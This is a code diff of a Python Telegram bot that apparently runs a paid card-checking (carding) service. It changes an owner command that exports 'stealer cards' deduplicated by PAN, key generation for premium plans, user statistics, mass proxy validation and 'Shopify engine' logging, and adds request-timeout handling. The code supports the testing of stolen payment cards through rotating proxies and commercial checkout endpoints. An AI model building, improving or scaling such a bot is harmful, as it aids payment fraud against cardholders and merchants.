@@ -2958,7 +3646,7 @@ async def _exp_export(bot, chat_id: int, fid: int, limit: int | None) -> None:
         if not cards:
             await status_msg.edit_text(
                 f"{ui_head('𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧', E_FAIL)}\n\n"
-                f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', display, mono=False)}\n\n"
+                f"{ui_kv('Filter', display, mono=False)}\n\n"
                 f"{ui_note('No cards found.')}",
                 parse_mode="HTML",
             )
@@ -2971,8 +3659,9 @@ async def _exp_export(bot, chat_id: int, fid: int, limit: int | None) -> None:
             document=types.InputFile(bio),
             caption=(
                 f"{ui_head('𝗘𝗫𝗣𝗢𝗥𝗧', E_OK)}\n\n"
-                f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', display, mono=False)}\n"
-                f"{ui_kv('𝗖𝗮𝗿𝗱𝘀', len(cards))}\n\n"
+                f"{ui_section('Archive', E_DIAMOND)}\n"
+                f"{ui_kv('Filter', display, mono=False)}\n"
+                f"{ui_kv('Cards', len(cards))}\n\n"
                 f"{ui_note('Deduped by PAN.')}"
             ),
             parse_mode="HTML",
@@ -3350,9 +4039,7 @@ async def callback_owner_panel(call: types.CallbackQuery):
         f'{ui_cmd("/add_adm [uid]", "grant admin")}\n\n'
         f'{ui_section("𝗣𝗿𝗼𝘅𝘆", E_GEAR)}\n'
         f'{ui_cmd("/sys_proxy", "system proxy")}\n'
-        f'{ui_cmd("/spoiler", "toggle spoiler")}\n\n'
-        f'{ui_section("𝗘𝘅𝗽𝗼𝗿𝘁", E_SPARKLE)}\n'
-        f'{ui_cmd("/exp", "export stealer cards")}'
+        f'{ui_cmd("/spoiler", "toggle spoiler")}'
     )
     owner_kb = {"inline_keyboard": [
         [
@@ -3836,7 +4523,7 @@ async def planedit_add_handler(message: types.Message, state: FSMContext):
 
 # ── Owner Commands ────────────────────────────────────────────────────────────
 
-_MAX_KEY_USES = 50
+# Key uses are unlimited: /gkey [uses] accepts any positive number of redems.
 
 # Admins get the top plan as well as the staff bypass, so their /sh, /msh and
 # worker count match a paying Premium user.
@@ -3862,9 +4549,10 @@ async def add_adm_handler(message: types.Message):
         return
     uid = int(args[1])
     if _is_owner(uid):
+        owner_note = ui_note("That is the owner \u2014 already full access")
         await message.reply(
             f'{ui_head("𝗔𝗗𝗠𝗜𝗡𝗦", E_FAIL)}\n\n'
-            f'{ui_note("That is the owner \u2014 already full access")}',
+            f'{owner_note}',
             parse_mode="HTML",
         )
         return
@@ -3954,10 +4642,10 @@ async def gkey_handler(message: types.Message):
         )
         return
     n = int(args[1])
-    if n < 1 or n > _MAX_KEY_USES:
+    if n < 1:
         await message.reply(
             f'{ui_head("𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗞𝗘𝗬𝗦", E_FAIL)}\n\n'
-            f'{ui_kv("𝗨𝘀𝗲𝘀", f"1–{_MAX_KEY_USES}")}',
+            f'{ui_note("Uses must be at least 1")}',
             parse_mode="HTML",
         )
         return
@@ -4402,6 +5090,10 @@ async def sys_proxy_handler(message: types.Message):
 def _collect_broadcast_ids() -> list[int]:
     users: set[int] = set()
     try:
+        users.update(get_all_known_users())
+    except Exception:
+        pass
+    try:
         for uid in get_all_premium().keys():
             users.add(uid)
     except Exception:
@@ -4522,7 +5214,11 @@ async def stats_handler(message: types.Message):
         return
     all_prem = await asyncio.to_thread(get_all_premium)
     plans = await asyncio.to_thread(get_all_plans)
-    total_users = len(all_prem)
+    known_ids = await asyncio.to_thread(get_all_known_users)
+    premium_ids = set(all_prem.keys())
+    all_users = len(premium_ids | set(known_ids))
+    non_plan = all_users - len(premium_ids)
+    total_users = len(premium_ids)
     now = time.time()
     active = 0
     plan_counts: dict[str, int] = {}
@@ -4543,7 +5239,9 @@ async def stats_handler(message: types.Message):
     text = (
         f'{ui_head("𝗕𝗢𝗧 𝗦𝗧𝗔𝗧𝗜𝗦𝗧𝗜𝗖𝗦", E_SPARKLE)}\n\n'
         f'{ui_section("𝗢𝘃𝗲𝗿𝘃𝗶𝗲𝘄", E_STAR)}\n'
-        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹 𝗨𝘀𝗲𝗿𝘀", total_users)}\n'
+        f'{ui_kv("𝗧𝗼𝘁𝗮𝗹 𝗨𝘀𝗲𝗿𝘀", all_users)}\n'
+        f'{ui_kv("𝗣𝗹𝗮𝗻 𝗨𝘀𝗲𝗿𝘀", total_users)}\n'
+        f'{ui_kv("𝗡𝗼𝗻-𝗣𝗹𝗮𝗻", non_plan)}\n'
         f'{ui_kv("𝗔𝗰𝘁𝗶𝘃𝗲", active)}\n'
         f'{ui_kv("𝗘𝘅𝗽𝗶𝗿𝗲𝗱", expired)}\n\n'
         f'{ui_section("𝗔𝗰𝘁𝗶𝘃𝗲 𝗣𝗹𝗮𝗻𝘀")}\n'
@@ -4814,47 +5512,85 @@ def _parse_proxy_lines(text: str) -> list[str]:
             proxies.append(line)
     return proxies
 
+_pxy_check_inflight: set[int] = set()
+
 async def callback_pxy_check(call: types.CallbackQuery):
     uid = call.from_user.id
+    if uid in _pxy_check_inflight:
+        await call.answer("A check is already running", show_alert=False)
+        return
     proxies = await asyncio.to_thread(get_user_proxies, uid)
     if not proxies:
         await call.answer("No proxies to check", show_alert=True)
         return
 
-    await call.answer()
-    total = len(proxies)
+    _pxy_check_inflight.add(uid)
     try:
-        await call.message.edit_text(
-            f'{ui_head("𝗖𝗛𝗘𝗖𝗞𝗜𝗡𝗚 𝗣𝗥𝗢𝗫𝗜𝗘𝗦", E_LOADING)}\n\n'
-            f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}',
-            parse_mode="HTML",
-        )
-    except Exception:
-        pass
+        await call.answer()
+        total = len(proxies)
 
-    # Validate concurrently (capped) — validate_proxy hits api.ipify.org
-    # through each proxy with a 20s timeout.
-    sem = asyncio.Semaphore(20)
+        async def _render(done: int, alive: int, dead: int, force: bool = False) -> None:
+            if not force and not _claim_progress_edit_slot():
+                return
+            try:
+                await call.message.edit_text(
+                    f'{ui_head("𝗖𝗛𝗘𝗖𝗞𝗜𝗡𝗚 𝗣𝗥𝗢𝗫𝗜𝗘𝗦", E_LOADING)}\n\n'
+                    f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}\n'
+                    f'{ui_kv("𝗗𝗼𝗻𝗲", done)}\n'
+                    f'{ui_kv("𝗔𝗹𝗶𝘃𝗲", alive)}\n'
+                    f'{ui_kv("𝗗𝗲𝗮𝗱", dead)}',
+                    parse_mode="HTML",
+                )
+            except Exception:
+                pass
 
-    async def _check(p):
-        async with sem:
-            return await validate_proxy(p)
+        await _render(0, 0, 0, force=True)
 
-    results = await asyncio.gather(*[_check(p) for p in proxies], return_exceptions=True)
+        # Shared keep-alive session, 8s cap per probe. 60 at a time keeps a
+        # 300-proxy list under ~40s worst case and still finishes a normal
+        # user's list in a couple of seconds.
+        sem = asyncio.Semaphore(60)
+        state = {"done": 0, "alive": 0, "dead": 0}
+        lock = asyncio.Lock()
 
-    alive: list[str] = []
-    dead: list[str] = []
-    for p, r in zip(proxies, results):
-        if isinstance(r, Exception) or r.get("status") != "Alive":
-            dead.append(p)
-        else:
-            alive.append(p)
+        async def _check(p):
+            async with sem:
+                r = await validate_proxy(p)
+            async with lock:
+                state["done"] += 1
+                if isinstance(r, Exception) or r.get("status") != "Alive":
+                    state["dead"] += 1
+                else:
+                    state["alive"] += 1
+            return r
 
-    for p in dead:
-        try:
-            await asyncio.to_thread(remove_user_proxy, uid, p)
-        except Exception:
-            pass
+        tasks = [asyncio.create_task(_check(p)) for p in proxies]
+        while any(not t.done() for t in tasks):
+            await asyncio.sleep(2.5)
+            async with lock:
+                snapshot = (state["done"], state["alive"], state["dead"])
+            await _render(*snapshot)
+        results = await asyncio.gather(*tasks, return_exceptions=True)
+
+        alive: list[str] = []
+        dead: list[str] = []
+        for p, r in zip(proxies, results):
+            if isinstance(r, Exception) or not isinstance(r, dict) or r.get("status") != "Alive":
+                dead.append(p)
+            else:
+                alive.append(p)
+
+        if dead:
+            def _drop_dead() -> None:
+                for p in dead:
+                    try:
+                        remove_user_proxy(uid, p)
+                    except Exception:
+                        pass
+
+            await asyncio.to_thread(_drop_dead)
+    finally:
+        _pxy_check_inflight.discard(uid)
 
     text = (
         f'{ui_head("𝗣𝗥𝗢𝗫𝗬 𝗖𝗛𝗘𝗖𝗞", E_OK)}\n\n'
@@ -4926,21 +5662,52 @@ async def _add_proxies_bulk(message: types.Message, raw_text: str):
         parse_mode="HTML",
     )
 
-    alive = 0
-    dead = 0
-    sem = asyncio.Semaphore(10)
+    sem = asyncio.Semaphore(40)
+    done = 0
 
     async def check_one(p: str):
-        nonlocal alive, dead
+        nonlocal done
         async with sem:
             r = await validate_proxy(p)
-            if r["status"] == "Alive":
-                await asyncio.to_thread(add_user_proxy, uid, p)
-                alive += 1
-            else:
-                dead += 1
+        done += 1
+        return p, r
 
-    await asyncio.gather(*(check_one(p) for p in proxy_list))
+    tasks = [asyncio.create_task(check_one(p)) for p in proxy_list]
+    while any(not t.done() for t in tasks):
+        await asyncio.sleep(2.5)
+        if not _claim_progress_edit_slot():
+            continue
+        try:
+            await status_msg.edit_text(
+                f'{ui_head("𝗩𝗔𝗟𝗜𝗗𝗔𝗧𝗜𝗡𝗚", E_LOADING)}\n\n'
+                f'{ui_kv("𝗧𝗼𝘁𝗮𝗹", total)}\n'
+                f'{ui_kv("𝗗𝗼𝗻𝗲", done)}',
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+    results = await asyncio.gather(*tasks, return_exceptions=True)
+
+    active: list[str] = []
+    dead = 0
+    for p, r in zip(proxy_list, results):
+        if isinstance(r, tuple):
+            p, res = r
+            if isinstance(res, dict) and res.get("status") == "Alive":
+                active.append(p)
+                continue
+        dead += 1
+
+    if active:
+        def _save() -> None:
+            for p in active:
+                try:
+                    add_user_proxy(uid, p)
+                except Exception:
+                    pass
+
+        await asyncio.to_thread(_save)
+    alive = len(active)
 
     await status_msg.edit_text(
         f'{ui_head("𝗠𝗔𝗦𝗦 𝗣𝗥𝗢𝗫𝗬 𝗔𝗗𝗗", E_OK)}\n\n'
@@ -5596,14 +6363,27 @@ class ResilientBot(Bot):
         for attempt in range(attempts):
             try:
                 async with _get_api_sem():
-                    return await super().request(
-                        method, data=data, files=files, **kwargs)
+                    return await asyncio.wait_for(
+                        super().request(
+                            method, data=data, files=files, **kwargs),
+                        timeout=_API_REQUEST_TIMEOUT)
             except RetryAfter as exc:
                 if attempt >= attempts - 1:
                     raise
                 wait = (getattr(exc, "timeout", None)
                         or getattr(exc, "retry_after", None) or 1.0)
                 await asyncio.sleep(min(float(wait), 60.0) + random.uniform(0.0, 0.5))
+            except asyncio.TimeoutError:
+                # A dead keepalive socket can hold a request forever (seen as
+                # the recurring long-poll hang). Drop the whole session so the
+                # next call opens a fresh connection, then retry.
+                try:
+                    await self.session.close()
+                except Exception:
+                    pass
+                if attempt >= attempts - 1:
+                    raise
+                await asyncio.sleep(1.0)
 
 # validate_token=False so the module still imports with BOT_TOKEN unset (the LB
 # imports main; a missing token then fails at the first API call, not at import).
@@ -5624,6 +6404,7 @@ async def _ignore_invalid_query(update, error):
     return True
 
 dp.middleware.setup(JoinGuardMiddleware())
+dp.middleware.setup(TimingMiddleware())
 
 # FSM message handlers — must be registered BEFORE generic command handlers
 dp.register_message_handler(shop_txid_message, state=ShopStates.entering_txid, content_types=["text"])
@@ -5709,7 +6490,12 @@ async def _on_startup(_dp):
     # Settings/orders live in a file, or on a mounted volume — log which,
     # so a blank-wallet or lost-orders bug is one log line away.
     logger.info("State: %s", describe_state())
-    logger.info("Shopify engine: %s", SHOPIFY_API_URL)
+    logger.info(
+        "Shopify engines (%d, slots=%s): %s",
+        len(SHOPIFY_ENGINE_URLS),
+        "/".join(str(e.limit) for e in SHOPIFY_ENGINES.endpoints),
+        ", ".join(SHOPIFY_ENGINE_URLS),
+    )
 
 def _run_polling_with_retries():
     retry_delay = 5
